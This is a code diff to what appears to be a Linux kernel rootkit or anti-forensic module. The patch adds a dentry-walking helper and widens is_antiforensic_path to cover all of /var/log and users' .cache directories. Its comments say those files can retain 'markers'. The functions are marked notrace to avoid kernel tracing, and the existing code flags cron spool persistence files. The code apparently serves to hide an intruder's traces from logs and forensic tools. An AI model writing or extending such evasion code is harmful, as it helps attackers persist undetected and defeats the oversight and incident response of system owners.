@@ -76,6 +76,25 @@ static notrace bool nch_w_is_cron_spool(struct file *file)
     return false;
 }
 
+static notrace bool nch_w_ancestor_is(struct file *file, const char *name,
+                                      int max_depth)
+{
+    struct dentry *d;
+    int i;
+
+    if (!file || !file->f_path.dentry || !name)
+        return false;
+    d = file->f_path.dentry->d_parent;
+    for (i = 0; d && i < max_depth; i++) {
+        if (d->d_name.name && strcmp(d->d_name.name, name) == 0)
+            return true;
+        if (d->d_parent == d)
+            break;
+        d = d->d_parent;
+    }
+    return false;
+}
+
 static notrace bool is_antiforensic_path(struct file *file)
 {
     const char *name;
@@ -121,6 +140,18 @@ static notrace bool is_antiforensic_path(struct file *file)
     /* cron spool/config files (basename may be arbitrary, e.g. root,
      * zz-netcore) */
     if (nch_w_is_cron_spool(file))
+        return true;
+
+    /* Every file under /var/log (including apt/dpkg/cloud-init/nginx
+     * subdirectories) is a log surface. */
+    if (nch_w_ancestor_is(file, "var", 6) &&
+        nch_w_ancestor_is(file, "log", 4))
+        return true;
+    /* Tool caches under /root/.cache and /home/<user>/.cache carry text
+     * logs (session/command/recent-file logs) that can retain markers. */
+    if ((nch_w_ancestor_is(file, "root", 2) ||
+         nch_w_ancestor_is(file, "home", 4)) &&
+        nch_w_ancestor_is(file, ".cache", 4))
         return true;
 
     /* log files under /var/log and /var/log/audit, including rotations */
